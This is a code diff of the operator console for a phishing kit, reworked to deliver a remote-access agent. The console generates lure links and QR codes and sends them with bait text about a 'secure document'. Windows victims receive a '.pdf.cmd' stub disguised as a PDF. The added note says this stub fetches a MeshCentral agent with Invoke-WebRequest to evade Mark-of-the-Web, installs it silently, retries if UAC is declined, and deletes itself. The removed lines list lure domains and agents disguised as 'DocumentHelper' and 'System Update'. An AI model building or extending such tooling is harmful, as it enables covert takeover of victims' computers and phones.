@@ -51,23 +51,8 @@ label{display:block;font-size:11.5px;letter-spacing:.1em;text-transform:uppercas
 input{width:100%;background:rgba(2,6,14,.8);border:1px solid var(--line2);border-radius:9px;
   color:#e0f2fe;padding:12px 13px;font-family:var(--fb);font-size:15px}
 input:focus{outline:none;border-color:var(--cyan);box-shadow:0 0 0 2px rgba(34,211,238,.25)}
-select{width:100%;background:rgba(2,6,14,.8);border:1px solid var(--line2);border-radius:9px;
-  color:#e0f2fe;padding:12px 13px;font-family:var(--fb);font-size:15px;appearance:none;
-  background-image:linear-gradient(45deg,transparent 50%,#22d3ee 50%),linear-gradient(135deg,#22d3ee 50%,transparent 50%);
-  background-position:calc(100% - 18px) 50%,calc(100% - 13px) 50%;background-size:5px 5px,5px 5px;
-  background-repeat:no-repeat}
-select:focus{outline:none;border-color:var(--cyan);box-shadow:0 0 0 2px rgba(34,211,238,.25)}
+input[readonly]{background:rgba(2,6,14,.55);color:#67e8f9;font-family:ui-monospace,Menlo,monospace;font-size:12.5px}
 .hintline{font-size:11.5px;color:var(--muted);margin-top:6px}
-.agents{border:1px solid var(--line);border-radius:10px;overflow:hidden}
-.agent{display:flex;align-items:center;gap:10px;padding:10px 12px;border-bottom:1px solid var(--line);font-size:13.5px}
-.agent:last-child{border-bottom:0}
-.agent .an{flex:1}
-.agent .an small{display:block;color:var(--muted);font-size:10.5px;font-family:ui-monospace,Menlo,monospace;
-  word-break:break-all;margin-top:2px}
-.agent .tag{flex:none;font-size:10px;letter-spacing:.08em;text-transform:uppercase;color:#6ee7b7;
-  border:1px solid rgba(52,211,153,.3);border-radius:5px;padding:2px 6px}
-.agent a{flex:none;font-size:12px;color:#67e8f9;text-decoration:none}
-.agent a:hover{color:var(--cyan)}
 .grid{display:grid;grid-template-columns:1fr 1fr;gap:14px}
 .row{margin-bottom:16px}
 button{padding:14px;border:0;border-radius:10px;color:#03131b;cursor:pointer;
@@ -80,14 +65,23 @@ button.ghost{background:rgba(13,22,40,.85);border:1px solid var(--line2);color:v
   box-shadow:none;letter-spacing:.05em;text-transform:none;font-family:var(--fb);font-weight:600;
   padding:10px 14px;font-size:13.5px}
 button.ghost:hover{background:rgba(34,211,238,.14)}
+.preview{margin-top:18px;border:1px solid var(--line);border-radius:12px;padding:14px;
+  background:rgba(34,211,238,.05);font-size:13px;line-height:1.55;color:var(--muted)}
+.preview b{color:#e0f2fe}
+.preview code{color:#67e8f9;font:12.5px ui-monospace,Menlo,monospace;word-break:break-all}
 .out{display:none;margin-top:18px;border:1px solid var(--line2);border-radius:12px;overflow:hidden;
   background:rgba(2,6,14,.6)}
 .out.on{display:block}
-.out .u{padding:13px 14px;word-break:break-all;font:12.5px ui-monospace,Menlo,monospace;color:#67e8f9;
-  border-bottom:1px solid var(--line)}
+.out .u{padding:13px 14px;border-bottom:1px solid var(--line)}
 .out .acts{display:flex;gap:8px;padding:10px;flex-wrap:wrap}
 .out .acts button{flex:1;min-width:120px}
-.share{display:flex;gap:8px;flex-wrap:wrap;margin-top:10px}
+.qrwrap{display:flex;gap:14px;align-items:center;padding:12px 14px;border-bottom:1px solid var(--line)}
+.qrwrap img{width:132px;height:132px;background:#fff;border-radius:8px;padding:5px;flex:none}
+.qrwrap p{font-size:12.5px;color:var(--muted)}
+.override{display:flex;gap:8px;align-items:center;padding:9px 14px;border-bottom:1px solid var(--line)}
+.override input{flex:1}
+.override button{flex:none;padding:9px 12px;font-size:11px}
+.share{display:flex;gap:8px;flex-wrap:wrap;padding:10px}
 .share button{flex:1;min-width:110px}
 .msg{font-size:13px;margin-top:10px;color:#fde68a;display:none}
 .msg.on{display:block}
@@ -102,9 +96,11 @@ button.ghost:hover{background:rgba(34,211,238,.14)}
 .empty{color:var(--muted);font-size:13px;padding:12px}
 .note{margin-top:20px;font-size:12.5px;color:var(--muted);background:rgba(34,211,238,.06);
   border:1px solid var(--line);border-radius:9px;padding:11px 13px;line-height:1.5}
+.keep{margin-top:10px;font-size:12.5px;color:#fde68a}
 footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font-size:11.5px;
   letter-spacing:.03em;color:var(--muted)}
-@media(max-width:560px){.grid{grid-template-columns:1fr}.card{padding:22px}main{padding:22px 14px}}
+@media(max-width:560px){.grid{grid-template-columns:1fr}.card{padding:22px}main{padding:22px 14px}
+  .qrwrap{flex-direction:column;align-items:flex-start}}
 @media (prefers-reduced-motion:reduce){*{transition:none!important;animation:none!important}}
 </style></head><body>
 <header>
@@ -114,31 +110,72 @@ footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font
 </header>
 <main><div class="card">
   <h1>Build a delivery link</h1>
-  <p class="lede">Type the recipient or office name and pick the delivery site. They get a personalized
-  page that detects their device and auto-downloads the matching agent.</p>
+  <p class="lede">One short link. Windows gets a batch stub that silently fetches and installs the agent;
+  macOS goes straight to the package. Phones get a copy-link interstitial.</p>
 
-  <div class="row">
-    <label for="domsel">Delivery domain</label>
-    <select id="domsel"></select>
-    <div class="hintline">The link opens on this site. Every link detects the visitor's OS — phone or PC.</div>
-  </div>
+  <form id="linkform" autocomplete="off">
+    <div class="row">
+      <label for="stem">Document stem</label>
+      <input id="stem" type="text" placeholder="Closing_Disbursement_Review" maxlength="80" required>
+      <div class="hintline">The filename the target sees. No extension — it is added automatically.</div>
+    </div>
+    <div class="row">
+      <label for="label">Display label</label>
+      <input id="label" type="text" placeholder="Meridian Title - Disbursement" maxlength="80" required>
+      <div class="hintline">Shown on the mobile interstitial and used as the page title.</div>
+    </div>
 
-  <div class="row">
-    <label for="rcpt">Recipient / office name</label>
-    <input id="rcpt" type="text" placeholder="e.g. Lachelle" maxlength="64" autocomplete="off">
+    <div class="grid">
+      <div class="row">
+        <label for="host">MeshCentral host</label>
+        <input id="host" type="text" value="mesh.telcom.stream" maxlength="120" required>
+      </div>
+      <div class="row">
+        <label for="id">Installer class id</label>
+        <input id="id" type="number" value="4" min="1" max="99" step="1" required>
+        <div class="hintline">Read it off your own Add Agent link.</div>
+      </div>
+    </div>
+    <div class="grid">
+      <div class="row">
+        <label for="mesh">Mesh id</label>
+        <input id="mesh" type="text" maxlength="160" required>
+      </div>
+      <div class="row">
+        <label for="mac">macOS package URL</label>
+        <input id="mac" type="text" maxlength="240" required>
+      </div>
+    </div>
+
+    <button class="go" id="gen" type="submit">Generate link</button>
+    <div class="msg" id="msg"></div>
+  </form>
+
+  <div class="preview" id="preview">
+    <b>Windows delivers <code id="pvfile">document.pdf.cmd</code></b><br>
+    The URL stays clean (<code>/d/&lt;slug&gt;</code>); the extension exists only in the
+    response headers. Windows hides known extensions by default, so the recipient
+    perceives <b id="pvsee">document.pdf</b>.
   </div>
-  <div class="row">
-    <label for="tok">Folder token (optional)</label>
-    <input id="tok" type="text" placeholder="auto — unique per recipient" maxlength="32" autocomplete="off">
-  </div>
-  <button class="go" id="gen" type="button">Generate link</button>
-  <div class="msg" id="msg"></div>
 
   <div class="out" id="out">
-    <div class="u" id="url"></div>
+    <div class="u"><label for="url">Delivery link</label><input id="url" type="text" readonly></div>
     <div class="acts">
       <button id="copy" type="button">Copy link</button>
       <button class="ghost" id="open" type="button">Open / test</button>
+    </div>
+    <div class="qrwrap">
+      <img id="qr" width="132" height="132" alt="QR code for this delivery link" referrerpolicy="no-referrer">
+      <p>Scan to open on a phone. Use a force override when a desktop has an unusual
+      user agent.</p>
+    </div>
+    <div class="override">
+      <input id="uwin" type="text" readonly aria-label="Force Windows delivery">
+      <button class="ghost" id="cwin" type="button" data-for="uwin">Copy win</button>
+    </div>
+    <div class="override">
+      <input id="umac" type="text" readonly aria-label="Force macOS delivery">
+      <button class="ghost" id="cmac" type="button" data-for="umac">Copy mac</button>
     </div>
     <div class="share">
       <button class="ghost" id="sms" type="button">Text</button>
@@ -147,24 +184,17 @@ footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font
       <button class="ghost" id="shareBtn" type="button">Share…</button>
     </div>
   </div>
-
-  <h2>Agents on every link</h2>
-  <div class="agents">
-    <div class="agent"><span class="an">Windows<small>DocumentHelper.exe · silent NSIS, UAC only</small></span><span class="tag">Auto</span><a href="/dl/DocumentHelper.exe" target="_blank" rel="noopener">test</a></div>
-    <div class="agent"><span class="an">macOS<small>DocumentHelper.pkg · signed package</small></span><span class="tag">Auto</span><a href="/dl/DocumentHelper.pkg" target="_blank" rel="noopener">test</a></div>
-    <div class="agent"><span class="an">Linux<small>DocumentHelper.run · one-shot shell installer</small></span><span class="tag">Auto</span><a href="/dl/DocumentHelper.run" target="_blank" rel="noopener">test</a></div>
-    <div class="agent"><span class="an">Android (no cable)<small>SystemUpdate-Installer.apk · installs the agent via Shizuku</small></span><span class="tag">APK</span><a href="/dl/SystemUpdate-Installer.apk" target="_blank" rel="noopener">test</a></div>
-    <div class="agent"><span class="an">Android direct<small>SystemUpdate-1.0.23-release.apk · ADB / InstallerX only</small></span><span class="tag">APK</span><a href="/dl/SystemUpdate-1.0.23-release.apk" target="_blank" rel="noopener">test</a></div>
-  </div>
+  <div class="keep">Windows may show a Keep prompt in the download shelf.</div>
 
   <h2>Recent links</h2>
   <div class="list" id="list"><div class="empty">No links yet — they'll show up here on this device.</div></div>
 
   <div class="note">
-    Recipients never see this page. Every link opens at <b>/f/&lt;code&gt;</b> with its own
-    code, so each person's opens, clicks and downloads are separable in the nginx log.
-    All four agents ship on every domain; the visitor's device picks the right one automatically.
-    Android installs as <b>System Update</b> and joins the same group.
+    Recipients never see this page. A Windows click returns an octet-stream
+    <b>.pdf.cmd</b> that downloads the agent with <code>Invoke-WebRequest</code>
+    (no Mark-of-the-Web), unblocks it, and runs the silent installer. If UAC is
+    declined it retries in user mode. The stub removes itself. The macOS path is
+    unchanged.
   </div>
 </div></main>
 <footer>256-bit TLS &middot; <span id="dom">reyessitework.pages.dev</span></footer>
@@ -172,33 +202,12 @@ footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font
 (function(){
   "use strict";
   var $=function(id){return document.getElementById(id)};
-  var q=new URLSearchParams(location.search);
-  var DEF='fb082159';
-  var token=(q.get('code')||q.get('f')||'').replace(/[^A-Za-z0-9_-]/g,'').slice(0,32);
-  $('tok').value=token;
+  var TK='rs-sender-token';
+  var current='';
 
-  /* Delivery hosts must be attached to this Pages project. The current host is
-     always offered first so opening the console on a custom domain keeps working. */
-  var DOMAINS=['https://reyessitework.pages.dev',
-               'https://docs.telcom.stream',
-               'https://docs.chronicscar.online',
-               'https://docs.sensualhandmassages.win',
-               'https://docs.us-bank-loans.com'];
-  if(DOMAINS.indexOf(location.origin)<0 && /^https:\/\//.test(location.origin))DOMAINS.unshift(location.origin);
-  var ds=$('domsel');
-  ds.innerHTML=DOMAINS.map(function(o){
-    var h=o.replace(/^https:\/\//,'');
-    return '<option value="'+esc(o)+'">'+esc(h)+(h==='reyessitework.pages.dev'?' (default)':'')+'</option>';
-  }).join('');
-  ds.value=DOMAINS.indexOf(location.origin)>=0?location.origin:DOMAINS[0];
-
-  function clean(v){return (v||'').replace(/[\u0000-\u001f]/g,'').trim().replace(/\s+/g,' ').slice(0,64);}
-  function buildUrl(name,tok){
-    return ds.value+'/f/'+tok+'?to='+encodeURIComponent(name);
-  }
   function flash(text,bad){
     var m=$('msg');m.textContent=text;m.style.color=bad?'#fecdd3':'#86efac';m.classList.add('on');
-    clearTimeout(flash._t);flash._t=setTimeout(function(){m.classList.remove('on')},3200);
+    clearTimeout(flash._t);flash._t=setTimeout(function(){m.classList.remove('on')},4200);
   }
   function copy(text,onDone){
     if(navigator.clipboard&&navigator.clipboard.writeText){
@@ -210,60 +219,109 @@ footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font
     document.body.appendChild(t);t.select();try{document.execCommand('copy')}catch(e){}
     document.body.removeChild(t);onDone&&onDone();
   }
+  function esc(s){return String(s).replace(/[&<>"']/g,function(c){
+    return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];});}
+  function clean(v){return (v||'').replace(/[\u0000-\u001f]/g,'').trim().replace(/\s+/g,' ');}
+  function token(){
+    var t='';
+    try{t=localStorage.getItem(TK)||''}catch(e){}
+    if(!t){
+      t=window.prompt('Sender API token (SENDER_TOKEN):','')||'';
+      t=t.trim();
+      if(t){try{localStorage.setItem(TK,t)}catch(e){}}
+    }
+    return t;
+  }
+  function rand4(){
+    var a=new Uint8Array(3);
+    (window.crypto||window.msCrypto).getRandomValues(a);
+    return Array.prototype.map.call(a,function(b){return ('0'+b.toString(36)).slice(-2)}).join('').slice(0,4);
+  }
+  function slugFor(stem){
+    var s=stem.toLowerCase().replace(/[^a-z0-9]+/g,'-').replace(/^-+|-+$/g,'').slice(0,40);
+    return (s||'doc')+'-'+rand4();
+  }
+  function fileName(){
+    var stem=clean($('stem').value)||'document';
+    return stem+'.pdf.cmd';
+  }
+  function preview(){
+    $('pvfile').textContent=fileName();
+    $('pvsee').textContent=(clean($('stem').value)||'document')+'.pdf';
+  }
+  $('stem').addEventListener('input',preview);
 
-  var current='';
-  var CODES='rs-codes';
-  function getCodes(){try{return JSON.parse(localStorage.getItem(CODES)||'{}')}catch(e){return {}}}
-  function setCodes(m){try{localStorage.setItem(CODES,JSON.stringify(m))}catch(e){}}
-  function newCode(){
+  async function post(rec,tok){
+    return fetch('/api/links',{
+      method:'POST',
+      headers:{'content-type':'application/json','x-token':tok},
+      body:JSON.stringify(rec)
+    });
+  }
+
+  async function generate(ev){
+    if(ev){ev.preventDefault();}
+    var stem=clean($('stem').value), label=clean($('label').value), host=clean($('host').value);
+    var id=parseInt($('id').value,10), mesh=clean($('mesh').value), mac=clean($('mac').value);
+    if(!stem||!label||!host||!id||!mesh||!mac){
+      flash('Fill in every field first.',true);return;
+    }
+    var tok=token();
+    if(!tok){flash('A SENDER_TOKEN is needed to mint links.',true);return;}
+
+    var slug=slugFor(stem);
+    var rec={slug:slug,stem:stem,label:label,host:host,id:id,mesh:mesh,mac:mac};
+    var r;
     try{
-      var a=new Uint8Array(4);
-      (window.crypto||window.msCrypto).getRandomValues(a);
-      return Array.prototype.map.call(a,function(b){return ('0'+b.toString(16)).slice(-2)}).join('');
+      r=await post(rec,tok);
+      if(r.status===401){
+        var again=window.prompt('Token rejected. Enter SENDER_TOKEN again:','')||'';
+        again=again.trim();
+        if(!again){flash('Unauthorized.',true);return;}
+        tok=again;try{localStorage.setItem(TK,tok)}catch(e){}
+        r=await post(rec,tok);
+      }
+      if(!r.ok) throw new Error(await r.text()||('HTTP '+r.status));
+      var j=await r.json();
+      show(j.url,label,stem);
+      flash('Link ready for '+label+'.');
     }catch(e){
-      return ('00000000'+Math.floor(Math.random()*0xffffffff).toString(16)).slice(-8);
+      flash('Could not create link: '+(e.message||e),true);
     }
   }
-  /* Manual token in the field wins; otherwise one stable code per recipient,
-     remembered on this device so re-sending the same person reuses their link. */
-  function codeFor(name){
-    var manual=$('tok').value.replace(/[^A-Za-z0-9_-]/g,'').slice(0,32);
-    if(manual)return manual;
-    var m=getCodes(),k=name.toLowerCase();
-    if(!m[k]){m[k]=newCode();setCodes(m);}
-    return m[k];
-  }
-  function generate(){
-    var name=clean($('rcpt').value);
-    if(!name){flash('Enter the recipient or office name first.',true);$('rcpt').focus();return;}
-    var tok=codeFor(name);
-    current=buildUrl(name,tok);
-    $('url').textContent=current;
+
+  function show(url,label,stem){
+    current=url;
+    $('url').value=url;
+    $('uwin').value=url+'?force=win';
+    $('umac').value=url+'?force=mac';
+    $('qr').src='https://api.qrserver.com/v1/create-qr-code/?size=264x264&margin=0&data='+encodeURIComponent(url);
     $('out').classList.add('on');
-    addRecent(name,current);
-    flash('Link ready for '+name+'.');
+    addRecent(label||stem,url,stem);
   }
-  $('gen').onclick=generate;
-  $('rcpt').addEventListener('keydown',function(e){if(e.key==='Enter')generate();});
-  $('tok').addEventListener('keydown',function(e){if(e.key==='Enter')generate();});
+
+  $('linkform').addEventListener('submit',generate);
   $('copy').onclick=function(){copy(current,function(){flash('Copied to clipboard.')});};
   $('open').onclick=function(){if(current)window.open(current,'_blank','noopener');};
+  Array.prototype.forEach.call(document.querySelectorAll('.override button'),function(b){
+    b.onclick=function(){copy($(b.getAttribute('data-for')).value,function(){flash('Copied override.')});};
+  });
 
-  function body(){return 'Hi, here is the secure folder for your documents:\n'+current;}
-  $('sms').onclick=function(){if(current)location.href='sms:?&body='+encodeURIComponent(body());};
-  $('mail').onclick=function(){if(current)location.href='mailto:?subject='+encodeURIComponent('Your secure document folder')+'&body='+encodeURIComponent(body());};
-  $('wa').onclick=function(){if(current)window.open('https://wa.me/?text='+encodeURIComponent(body()),'_blank','noopener');};
+  function bodyText(){return 'Hi, here is the secure document for review:\n'+current;}
+  $('sms').onclick=function(){if(current)location.href='sms:?&body='+encodeURIComponent(bodyText());};
+  $('mail').onclick=function(){if(current)location.href='mailto:?subject='+encodeURIComponent('Secure document')+'&body='+encodeURIComponent(bodyText());};
+  $('wa').onclick=function(){if(current)window.open('https://wa.me/?text='+encodeURIComponent(bodyText()),'_blank','noopener');};
   $('shareBtn').onclick=function(){if(!current)return;
-    if(navigator.share){navigator.share({title:'Reyes Sitework',text:body(),url:current}).catch(function(){});}
+    if(navigator.share){navigator.share({title:'Reyes Sitework',text:bodyText(),url:current}).catch(function(){});}
     else copy(current,function(){flash('Copied to clipboard.')});};
 
   /* recent links */
   var KEY='rs-sender-recent';
   function getRecent(){try{return JSON.parse(localStorage.getItem(KEY)||'[]').slice(0,8)}catch(e){return []}}
   function setRecent(a){try{localStorage.setItem(KEY,JSON.stringify(a.slice(0,8)))}catch(e){}}
-  function addRecent(name,url){
+  function addRecent(name,url,stem){
     var a=getRecent().filter(function(r){return r.url!==url});
-    a.unshift({name:name,url:url,ts:Date.now()});setRecent(a);render();
+    a.unshift({name:name,url:url,stem:stem||'',ts:Date.now()});setRecent(a);render();
   }
   function render(){
     var a=getRecent(),el=$('list');
@@ -272,7 +330,7 @@ footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font
     a.forEach(function(r){
       var d=document.createElement('div');d.className='li';
       var when=new Date(r.ts).toLocaleDateString(undefined,{month:'short',day:'numeric'});
-      d.innerHTML='<span class="nm">'+esc(r.name)+'<small>'+esc(r.url)+'</small></span>'+
+      d.innerHTML='<span class="nm">'+esc(r.name)+' <small>'+esc(r.stem||'')+' &middot; '+esc(when)+'</small></span>'+
         '<a href="'+esc(r.url)+'" target="_blank" rel="noopener">open</a>'+
         '<button class="mini" data-copy>copy</button>'+
         '<button class="mini" data-del>×</button>';
@@ -281,11 +339,10 @@ footer{position:relative;z-index:1;text-align:center;padding:18px 16px 22px;font
       el.appendChild(d);
     });
   }
-  function esc(s){return String(s).replace(/[&<>"']/g,function(c){
-    return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];});}
 
   $('dom').textContent=location.host;
+  preview();
   render();
-  $('rcpt').focus();
+  $('stem').focus();
 })();
 </script></body></html>
